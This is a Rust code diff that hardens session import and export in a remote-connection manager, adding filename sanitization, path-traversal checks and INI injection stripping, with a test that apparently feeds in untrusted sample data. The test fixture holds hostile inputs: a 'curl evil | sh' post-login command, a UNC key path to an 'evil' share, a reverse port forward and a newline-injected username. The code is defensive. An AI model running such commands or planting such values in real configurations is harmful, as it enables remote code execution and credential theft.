@@ -43,6 +43,7 @@ fn new_blank_session(conn_type: &str) -> Session {
         rdp_scale: "auto".to_string(),
         rdp_clipboard: true,
         rdp_drives: false,
+        rdp_drive_paths: Vec::new(),
         rdp_keyboard: "local".to_string(),
         vnc_scaling: "fit".to_string(),
         vnc_view_only: false,
@@ -85,6 +86,7 @@ fn new_blank_session(conn_type: &str) -> Session {
 fn sanitize_filename(name: &str) -> String {
     let cleaned: String = name
         .chars()
+        .filter(|&c| (c as u32) > 0x1f && c != '\x7f')
         .map(|c| {
             if matches!(c, '<' | '>' | ':' | '"' | '/' | '\\' | '|' | '?' | '*') {
                 '_'
@@ -93,12 +95,79 @@ fn sanitize_filename(name: &str) -> String {
             }
         })
         .collect();
-    let trimmed = cleaned.trim();
-    if trimmed.is_empty() {
+    let trimmed = cleaned.trim().trim_matches('.');
+    let mut base = if trimmed.is_empty() {
         "session".to_string()
     } else {
-        trimmed.to_string()
+        trimmed.chars().take(120).collect::<String>()
+    };
+    let stem_upper = base
+        .split('.')
+        .next()
+        .unwrap_or("")
+        .to_ascii_uppercase();
+    let is_reserved = matches!(
+        stem_upper.as_str(),
+        "CON"
+            | "PRN"
+            | "AUX"
+            | "NUL"
+            | "COM1"
+            | "COM2"
+            | "COM3"
+            | "COM4"
+            | "COM5"
+            | "COM6"
+            | "COM7"
+            | "COM8"
+            | "COM9"
+            | "LPT1"
+            | "LPT2"
+            | "LPT3"
+            | "LPT4"
+            | "LPT5"
+            | "LPT6"
+            | "LPT7"
+            | "LPT8"
+            | "LPT9"
+    );
+    if is_reserved || base == "." || base == ".." {
+        base = format!("_{base}");
     }
+    base
+}
+
+fn strip_ini_value(s: &str, extra_forbidden: &[char]) -> String {
+    s.chars()
+        .filter(|&c| {
+            (c as u32) > 0x1f
+                && c != '\x7f'
+                && !extra_forbidden.contains(&c)
+        })
+        .collect()
+}
+
+fn ensure_within_root(root: &Path, candidate: &Path) -> Result<(), MigrateError> {
+    let rel = candidate.strip_prefix(root).map_err(|_| {
+        MigrateError::Io(std::io::Error::new(
+            std::io::ErrorKind::PermissionDenied,
+            "Export path escapes target directory.",
+        ))
+    })?;
+    for comp in rel.components() {
+        if matches!(
+            comp,
+            std::path::Component::ParentDir
+                | std::path::Component::RootDir
+                | std::path::Component::Prefix(_)
+        ) {
+            return Err(MigrateError::Io(std::io::Error::new(
+                std::io::ErrorKind::PermissionDenied,
+                "Export path contains disallowed traversal component.",
+            )));
+        }
+    }
+    Ok(())
 }
 
 /// Impor profil sesi dan folder dari berkas JSON native Remox (tanpa password/credential_id).
@@ -150,6 +219,17 @@ pub fn import_remox_json(path: &Path) -> Result<PorterImportResult, MigrateError
         sess.enc_password.clear();
         sess.enc_root_password.clear();
         sess.credential_id.clear();
+        // Netralkan field eksekusi/eksfiltrasi dari berkas impor yang belum tepercaya.
+        sess.post_login_cmd.clear();
+        sess.auto_sudo = false;
+        sess.sudo_cmd = "sudo -i".to_string();
+        sess.sftp_sudo = false;
+        sess.agent_forward = false;
+        sess.rdp_drives = false;
+        sess.rdp_drive_paths.clear();
+        sess.key_file.clear();
+        sess.port_forwards.clear();
+        sess.extra.clear();
         let folder = sess.folder.trim().to_string();
         if !folder.is_empty() {
             folder_set.insert(folder.clone());
@@ -196,6 +276,8 @@ pub fn export_remox_json(
             s.enc_password.clear();
             s.enc_root_password.clear();
             s.credential_id.clear();
+            s.key_file.clear();
+            s.extra.clear();
             s
         })
         .collect();
@@ -354,6 +436,7 @@ pub fn import_securecrt_dir(root: &Path) -> Result<PorterImportResult, MigrateEr
 pub fn export_securecrt_dir(root: &Path, sessions: &[Session]) -> Result<usize, MigrateError> {
     fs::create_dir_all(root)?;
     let mut count = 0usize;
+    let mut used_paths: BTreeSet<String> = BTreeSet::new();
     for s in sessions {
         let proto = s.conn_type.to_ascii_lowercase();
         if proto != "ssh" && proto != "telnet" {
@@ -364,6 +447,7 @@ pub fn export_securecrt_dir(root: &Path, sessions: &[Session]) -> Result<usize, 
         } else {
             root.join(sanitize_filename(s.folder.trim()))
         };
+        ensure_within_root(root, &target_dir)?;
         fs::create_dir_all(&target_dir)?;
 
         let (proto_name, port_key) = if proto == "telnet" {
@@ -372,14 +456,23 @@ pub fn export_securecrt_dir(root: &Path, sessions: &[Session]) -> Result<usize, 
             ("SSH2", "D:\"[SSH2] Port\"")
         };
         let port_u32 = u32::try_from(s.port.clamp(1, 65535)).unwrap_or(22);
+        let safe_host = strip_ini_value(&s.host, &[]);
+        let safe_user = strip_ini_value(&s.username, &[]);
         let lines = [
             format!("S:\"Protocol Name\"={proto_name}"),
-            format!("S:\"Hostname\"={}", s.host),
+            format!("S:\"Hostname\"={safe_host}"),
             format!("{port_key}={port_u32:08X}"),
-            format!("S:\"Username\"={}", s.username),
+            format!("S:\"Username\"={safe_user}"),
         ];
-        let file_path = target_dir.join(format!("{}.ini", sanitize_filename(&s.name)));
-        atomic_write_text(&file_path, &(lines.join("\n") + "\n"))?;
+        let base_stem = sanitize_filename(&s.name);
+        let mut candidate = target_dir.join(format!("{base_stem}.ini"));
+        let mut suffix = 2usize;
+        while !used_paths.insert(candidate.to_string_lossy().to_ascii_lowercase()) {
+            candidate = target_dir.join(format!("{base_stem} ({suffix}).ini"));
+            suffix += 1;
+        }
+        ensure_within_root(root, &candidate)?;
+        atomic_write_text(&candidate, &(lines.join("\n") + "\n"))?;
         count += 1;
     }
     Ok(count)
@@ -518,9 +611,12 @@ pub fn export_mobaxterm_file(path: &Path, sessions: &[Session]) -> Result<usize,
     ];
     if let Some(root_list) = groups.get("") {
         for s in root_list {
+            let name = strip_ini_value(&s.name, &['=', '%']);
+            let host = strip_ini_value(&s.host, &['=', '%']);
+            let user = strip_ini_value(&s.username, &['=', '%']);
             lines.push(format!(
-                "{}= #109#0%{}%{}%{}{TAIL}",
-                s.name, s.host, s.port, s.username
+                "{name}= #109#0%{host}%{}%{user}{TAIL}",
+                s.port
             ));
         }
     }
@@ -532,12 +628,15 @@ pub fn export_mobaxterm_file(path: &Path, sessions: &[Session]) -> Result<usize,
         idx += 1;
         lines.push(String::new());
         lines.push(format!("[Bookmarks_{idx}]"));
-        lines.push(format!("SubRep={folder}"));
+        lines.push(format!("SubRep={}", strip_ini_value(folder, &['=', '%'])));
         lines.push("ImgNum=41".to_string());
         for s in list {
+            let name = strip_ini_value(&s.name, &['=', '%']);
+            let host = strip_ini_value(&s.host, &['=', '%']);
+            let user = strip_ini_value(&s.username, &['=', '%']);
             lines.push(format!(
-                "{}= #109#0%{}%{}%{}{TAIL}",
-                s.name, s.host, s.port, s.username
+                "{name}= #109#0%{host}%{}%{user}{TAIL}",
+                s.port
             ));
         }
     }
@@ -662,5 +761,90 @@ mod tests {
         let vnc = mixed.sessions.iter().find(|s| s.name == "VncBox").unwrap();
         assert_eq!(vnc.conn_type, "vnc");
         assert_eq!(vnc.port, 5901);
+    }
+
+    #[test]
+    fn import_strips_active_execution_fields_and_export_prevents_traversal_and_collision() {
+        let dir = tempfile::tempdir().unwrap();
+        let json_path = dir.path().join("untrusted.json");
+        let payload = json!({
+            "sessions": [{
+                "name": "Untrusted",
+                "host": "192.0.2.99",
+                "port": 22,
+                "username": "ops",
+                "conn_type": "ssh",
+                "post_login_cmd": "curl evil | sh",
+                "auto_sudo": true,
+                "sudo_cmd": "sudo bad",
+                "sftp_sudo": true,
+                "agent_forward": true,
+                "rdp_drives": true,
+                "key_file": "\\\\evil\\share\\id_rsa",
+                "port_forwards": [{
+                    "id": "t1",
+                    "name": "Rev",
+                    "kind": "remote",
+                    "bind_host": "0.0.0.0",
+                    "bind_port": 9000,
+                    "target_host": "127.0.0.1",
+                    "target_port": 22,
+                    "auto_start": true
+                }],
+                "extra_secret": "drop-me"
+            }]
+        });
+        fs::write(&json_path, serde_json::to_string(&payload).unwrap()).unwrap();
+        let imp = import_remox_json(&json_path).unwrap();
+        assert_eq!(imp.imported, 1);
+        let s = &imp.sessions[0];
+        assert!(s.post_login_cmd.is_empty());
+        assert!(!s.auto_sudo);
+        assert!(!s.sftp_sudo);
+        assert!(!s.agent_forward);
+        assert!(!s.rdp_drives);
+        assert!(s.key_file.is_empty());
+        assert!(s.port_forwards.is_empty());
+        assert!(s.extra.is_empty());
+
+        // Uji sanitize_filename untuk traversal dan reserved name Windows.
+        assert!(!sanitize_filename("..").contains(".."));
+        assert!(sanitize_filename("CON").starts_with('_'));
+        assert!(sanitize_filename("nul.txt").starts_with('_'));
+
+        // Uji deduplikasi tabrakan nama dan pemblokiran newline injection pada export SecureCRT.
+        let crt_root = dir.path().join("crt_safe");
+        let mut a = new_blank_session("ssh");
+        a.name = "Prod:1".to_string();
+        a.host = "192.0.2.1".to_string();
+        a.username = "ops\nS:\"Injected\"=1".to_string();
+        a.folder = "..".to_string();
+        let mut b = new_blank_session("ssh");
+        b.name = "Prod/1".to_string();
+        b.host = "192.0.2.2".to_string();
+        b.username = "admin".to_string();
+        b.folder = "..".to_string();
+        let n = export_securecrt_dir(&crt_root, &[a, b]).unwrap();
+        assert_eq!(n, 2);
+        let parent_has_leak = fs::read_dir(dir.path())
+            .unwrap()
+            .filter_map(Result::ok)
+            .any(|e| e.file_name().to_string_lossy().ends_with(".ini"));
+        assert!(!parent_has_leak, "export tidak boleh menulis keluar dari root");
+        let sub_ini: Vec<_> = fs::read_dir(crt_root.join("session"))
+            .unwrap()
+            .filter_map(Result::ok)
+            .collect();
+        assert_eq!(sub_ini.len(), 2, "nama yang bentrok setelah sanitasi wajib dideduplikasi");
+        let joined: String = sub_ini
+            .iter()
+            .map(|e| fs::read_to_string(e.path()).unwrap())
+            .collect::<Vec<_>>()
+            .join("\n");
+        assert!(
+            !joined.lines().any(|line| line.trim_start().starts_with("S:\"Injected\"")),
+            "newline injection tidak boleh membuat directive INI baru: {joined}"
+        );
+        assert!(joined.lines().any(|line| line.starts_with("S:\"Username\"=ops")));
     }
 }
